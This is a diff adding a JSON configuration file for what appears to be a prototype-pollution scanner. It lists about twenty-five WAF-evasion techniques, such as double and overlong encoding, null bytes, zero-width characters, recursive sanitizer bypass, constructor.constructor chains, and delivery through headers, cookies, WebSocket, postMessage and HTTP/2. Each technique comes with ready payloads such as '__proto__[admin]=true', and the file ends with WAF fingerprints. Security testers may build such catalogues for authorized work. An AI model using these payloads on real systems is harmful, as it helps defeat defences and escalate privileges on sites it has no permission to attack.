@@ -1,0 +1,339 @@
+{
+  "techniques": [
+    {
+      "id": "double_url_encode",
+      "name": "Double URL Encoding",
+      "description": "Apply URL encoding twice. WAFs decode once; the app decodes again.",
+      "category": "encoding",
+      "transforms": {
+        "__": "%255f%255f",
+        "proto": "%2570%2572%256f%2574%256f",
+        "[": "%255b",
+        "]": "%255d",
+        ".": "%252e"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "%255f%255f%2570%2572%256f%2574%256f%255f%255f%255btest%255d",
+      "waf_targets": ["ModSecurity", "Cloudflare", "AWS WAF"]
+    },
+    {
+      "id": "unicode_fullwidth",
+      "name": "Unicode Full-Width Characters",
+      "description": "Replace ASCII chars with unicode full-width equivalents. Some WAFs only check ASCII.",
+      "category": "encoding",
+      "transforms": {
+        "_": "\uff3f",
+        ".": "\uff0e",
+        "[": "\uff3b",
+        "]": "\uff3d",
+        "p": "\uff50",
+        "r": "\uff52",
+        "o": "\uff4f",
+        "t": "\uff54",
+        "e": "\uff45",
+        "c": "\uff43",
+        "n": "\uff4e",
+        "s": "\uff53"
+      },
+      "example_before": "__proto__",
+      "example_after": "\uff3f\uff3fproto\uff3f\uff3f",
+      "waf_targets": ["generic regex-based WAFs"]
+    },
+    {
+      "id": "unicode_escape_js",
+      "name": "JavaScript Unicode Escape in Key Names",
+      "description": "Some query parsers interpret \\uXXXX escapes in key names before assignment.",
+      "category": "encoding",
+      "transforms": {
+        "_": "\\u005f",
+        "p": "\\u0070",
+        "r": "\\u0072",
+        "o": "\\u006f",
+        "t": "\\u0074",
+        "e": "\\u0065",
+        "c": "\\u0063",
+        "n": "\\u006e",
+        "s": "\\u0073"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "\\u005f\\u005fproto\\u005f\\u005f[test]",
+      "waf_targets": ["regex-based WAFs that don't decode unicode escapes"]
+    },
+    {
+      "id": "null_byte_inject",
+      "name": "Null Byte Injection",
+      "description": "Insert %00 or %0a within the payload. C-based WAFs may truncate at null byte.",
+      "category": "injection",
+      "transforms": {
+        "__proto__": "__pro%00to__",
+        "constructor": "con%00structor",
+        "prototype": "pro%00totype"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "__pro%00to__[test]",
+      "waf_targets": ["ModSecurity", "Nginx WAF modules"]
+    },
+    {
+      "id": "case_variation",
+      "name": "Case Variation",
+      "description": "Some WAFs use case-sensitive rules. Mix upper/lower case.",
+      "category": "obfuscation",
+      "transforms": {
+        "__proto__": "__Proto__",
+        "constructor": "Constructor",
+        "prototype": "Prototype"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "__Proto__[test]",
+      "waf_targets": ["case-sensitive regex WAFs"]
+    },
+    {
+      "id": "hpp_duplicate",
+      "name": "HTTP Parameter Pollution (Duplicate Params)",
+      "description": "Send the same parameter multiple times. Some frameworks merge arrays, others take last. WAF may only inspect first occurrence.",
+      "category": "protocol",
+      "example_before": "?__proto__[test]=pptest",
+      "example_after": "?safe_param=safe&__proto__[test]=pptest&__proto__[test]=pptest",
+      "waf_targets": ["WAFs that inspect only first occurrence of a param"]
+    },
+    {
+      "id": "chunked_transfer",
+      "name": "Chunked Transfer Encoding",
+      "description": "Send POST body in chunked encoding. Some WAFs reassemble improperly.",
+      "category": "protocol",
+      "applies_to": ["post_body"],
+      "headers": {
+        "Transfer-Encoding": "chunked",
+        "Content-Type": "application/json"
+      },
+      "waf_targets": ["WAFs with incomplete chunked reassembly"]
+    },
+    {
+      "id": "content_type_confusion",
+      "name": "Content-Type Confusion",
+      "description": "Mismatch declared Content-Type. Some WAFs only inspect JSON bodies; send PP as form data or multipart.",
+      "category": "protocol",
+      "applies_to": ["post_body"],
+      "variations": [
+        {"declared": "application/json", "actual": "application/x-www-form-urlencoded"},
+        {"declared": "text/plain", "actual": "application/json"},
+        {"declared": "application/x-www-form-urlencoded", "actual": "application/json"}
+      ],
+      "waf_targets": ["WAFs that filter based on Content-Type header"]
+    },
+    {
+      "id": "overlong_utf8",
+      "name": "Overlong UTF-8 Encoding",
+      "description": "Use non-shortest UTF-8 sequences for ASCII chars. Invalid by spec but accepted by some parsers.",
+      "category": "encoding",
+      "transforms": {
+        ".": "%c0%ae",
+        "[": "%c0%bb",
+        "]": "%c0%bd",
+        "_": "%c0%bf"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "%c0%bf%c0%bf%c0%bf%c0%bfproto%c0%bf%c0%bf%c0%bbtest%c0%bd",
+      "waf_targets": ["WAFs that normalize UTF-8 improperly"]
+    },
+    {
+      "id": "header_injection",
+      "name": "Header-Based Pollution",
+      "description": "Inject PP payloads via custom headers that the app copies to config objects.",
+      "category": "novel",
+      "headers_to_test": [
+        "X-Http-Method-Override",
+        "X-Forwarded-For",
+        "X-Real-IP",
+        "Referer",
+        "X-Custom-Header",
+        "CF-Connecting-IP",
+        "True-Client-IP"
+      ],
+      "example": "X-Config: __proto__[admin]=true",
+      "waf_targets": ["WAFs that don't inspect custom headers"]
+    },
+    {
+      "id": "json_nesting",
+      "name": "Deep JSON Nesting",
+      "description": "Use deeply nested JSON to evade flat-structure WAF rules.",
+      "category": "encoding",
+      "applies_to": ["post_body"],
+      "example_before": "{\"__proto__\":{\"test\":\"pptest\"}}",
+      "example_after": "{\"a\":{\"b\":{\"__proto__\":{\"test\":\"pptest\"}}}}",
+      "waf_targets": ["WAFs that only inspect top-level JSON keys"]
+    },
+    {
+      "id": "array_wrapped",
+      "name": "Array-Wrapped Payload",
+      "description": "Wrap the polluted key inside an array. Some parsers merge array values into object prototype.",
+      "category": "novel",
+      "example_before": "__proto__[test]=pptest",
+      "example_after": "[__proto__][test]=pptest",
+      "waf_targets": ["WAFs with incomplete array key normalization"]
+    },
+    {
+      "id": "path_traversal_proto",
+      "name": "Path Traversal + Proto Combination",
+      "description": "Combine path traversal with prototype pollution in REST path parameters.",
+      "category": "novel",
+      "example": "/api/users/..%2F__proto__[admin]=true",
+      "waf_targets": ["WAFs with separate path vs. query inspection logic"]
+    },
+    {
+      "id": "xml_entity_pollution",
+      "name": "XML/JSON Confusion via Entity Expansion",
+      "description": "Use XML entity encoding within JSON string values processed by a lenient parser.",
+      "category": "encoding",
+      "example": "{\"__proto__&lbrack;test&rbrack;\":\"pptest\"}",
+      "waf_targets": ["Apps with XML+JSON dual parsers"]
+    },
+    {
+      "id": "postmessage_pollution",
+      "name": "postMessage Prototype Pollution",
+      "description": "Send PP payload via window.postMessage to a listening page handler that deep-merges message data.",
+      "category": "novel",
+      "technique": "window.postMessage({\"__proto__\":{\"pptest\":\"1\"}}, '*')",
+      "waf_targets": ["No WAF coverage for postMessage"]
+    },
+    {
+      "id": "websocket_pollution",
+      "name": "WebSocket Message Pollution",
+      "description": "Send PP payload in a WebSocket message body where the server/client deep-merges JSON messages.",
+      "category": "novel",
+      "technique": "ws.send(JSON.stringify({\"__proto__\":{\"pptest\":\"1\"}}))",
+      "waf_targets": ["Most WAFs don't inspect WebSocket frames"]
+    },
+    {
+      "id": "cookie_based_pollution",
+      "name": "Cookie-Based Prototype Pollution",
+      "description": "Inject PP payload via cookie value when the app parses cookies into objects using vulnerable parsers.",
+      "category": "novel",
+      "example_cookie": "__proto__[admin]=true",
+      "waf_targets": ["WAFs that don't inspect cookie values for PP"]
+    },
+    {
+      "id": "recursive_sanitizer_bypass",
+      "name": "Recursive Sanitizer Bypass",
+      "description": "Embed __proto__ inside itself. Non-recursive filters strip the outer match, reconstructing the attack string. e.g. __pro__proto__to__ → after strip → __proto__",
+      "category": "encoding",
+      "transforms": {
+        "__proto__": "__pro__proto__to__",
+        "constructor": "con__proto__structor",
+        "prototype": "pro__proto__totype"
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "__pro__proto__to__[test]",
+      "waf_targets": ["ModSecurity", "custom application filters", "any non-recursive __proto__ strip"],
+      "dom_invader_origin": true
+    },
+    {
+      "id": "constructor_constructor_chain",
+      "name": "constructor.constructor Prototype Chain",
+      "description": "Use constructor.constructor to reach Function and then access prototype via a longer chain. Bypasses filters that only block __proto__ and one-level constructor.prototype.",
+      "category": "novel",
+      "example_before": "constructor[prototype][test]",
+      "example_after": "constructor[constructor][prototype][test]",
+      "transforms": {
+        "constructor[prototype]": "constructor[constructor][prototype]"
+      },
+      "waf_targets": ["WAFs blocking only __proto__ and direct constructor.prototype"]
+    },
+    {
+      "id": "html_entity_in_json",
+      "name": "HTML Entity Encoding in JSON Keys",
+      "description": "Use HTML entities in JSON key names that are decoded server-side before JSON parsing. Targets apps with dual HTML+JSON processing.",
+      "category": "encoding",
+      "applies_to": ["post_body"],
+      "example_before": "{\"__proto__\":{\"test\":\"1\"}}",
+      "example_after": "{\"&#95;&#95;proto&#95;&#95;\":{\"test\":\"1\"}}",
+      "waf_targets": ["WAFs that inspect raw JSON but app decodes entities before parsing"]
+    },
+    {
+      "id": "whitespace_injection",
+      "name": "Whitespace / Zero-Width Character Injection",
+      "description": "Insert unicode whitespace or zero-width characters inside key names. Some parsers strip whitespace before processing; WAFs see a different string.",
+      "category": "encoding",
+      "transforms": {
+        "__proto__": "__\u200bproto__",
+        "constructor": "con\u200bstructor",
+        "[": "\u200b["
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "__\u200bproto__[test]",
+      "waf_targets": ["WAFs that don't strip zero-width unicode before matching"]
+    },
+    {
+      "id": "tab_newline_injection",
+      "name": "Tab/Newline in Key Names",
+      "description": "Some query string parsers silently strip \\t or \\n from keys. WAF sees a broken key; parser sees a clean one.",
+      "category": "encoding",
+      "transforms": {
+        "__proto__": "__%09proto__",
+        ".": "%09.",
+        "[": "%09["
+      },
+      "example_before": "__proto__[test]",
+      "example_after": "__%09proto__[test]",
+      "waf_targets": ["WAFs that don't normalize horizontal tab in query strings"]
+    },
+    {
+      "id": "json_unicode_key_escape",
+      "name": "JSON Unicode Key Escape",
+      "description": "In JSON bodies, keys can use \\uXXXX escapes. The JSON parser resolves them; the WAF may not.",
+      "category": "encoding",
+      "applies_to": ["post_body"],
+      "example_before": "{\"__proto__\":{\"test\":\"1\"}}",
+      "example_after": "{\"\\u005f\\u005fproto\\u005f\\u005f\":{\"test\":\"1\"}}",
+      "waf_targets": ["WAFs inspecting JSON bodies without full Unicode normalisation"]
+    },
+    {
+      "id": "multipart_confusion",
+      "name": "Multipart Form-Data Confusion",
+      "description": "Send JSON PP payload as a multipart/form-data field named __proto__[key]. Some WAFs only inspect form field values, not names.",
+      "category": "protocol",
+      "applies_to": ["post_body"],
+      "example": "Content-Disposition: form-data; name=\"__proto__[test]\"\r\n\r\npp_sentinel",
+      "waf_targets": ["WAFs that don't inspect multipart field names for PP patterns"]
+    },
+    {
+      "id": "http2_pseudo_header",
+      "name": "HTTP/2 Pseudo-Header Injection",
+      "description": "Inject PP payload in HTTP/2 :path pseudo-header with unusual encoding. Some WAFs normalise HTTP/1.1 paths differently from HTTP/2.",
+      "category": "protocol",
+      "example": ":path: /?__proto__%5Btest%5D=1",
+      "waf_targets": ["WAFs with inconsistent HTTP/1 vs HTTP/2 path parsing"]
+    },
+    {
+      "id": "csp_xfo_strip",
+      "name": "CSP / X-Frame-Options Header Strip (Testing Aid)",
+      "description": "Remove Content-Security-Policy and X-Frame-Options response headers via proxy to allow full gadget scanning in iframes. AutoVader technique.",
+      "category": "testing_aid",
+      "proxy_rules": [
+        {"remove_response_header": "Content-Security-Policy"},
+        {"remove_response_header": "X-Frame-Options"},
+        {"remove_response_header": "X-Content-Type-Options"}
+      ],
+      "waf_targets": ["CSP that blocks inline scripts/eval — allows testing without production CSP restrictions"],
+      "autovader_origin": true
+    }
+  ],
+  "waf_detection_headers": [
+    "X-Sucuri-ID",
+    "X-Powered-By-Plesk",
+    "Server",
+    "X-Cache",
+    "CF-RAY",
+    "x-amzn-RequestId",
+    "X-SL-CompState",
+    "X-Akamai-Transformed"
+  ],
+  "waf_fingerprints": {
+    "cloudflare": {"header": "CF-RAY", "block_status": [403, 503]},
+    "aws_waf": {"header": "x-amzn-RequestId", "block_status": [403]},
+    "akamai": {"header": "X-Akamai-Transformed", "block_status": [403]},
+    "modsecurity": {"body_contains": "ModSecurity", "block_status": [403, 406]},
+    "sucuri": {"header": "X-Sucuri-ID", "block_status": [403]},
+    "cloudfront": {"header": "X-Cache", "value_contains": "cloudfront", "block_status": [403]}
+  }
+}
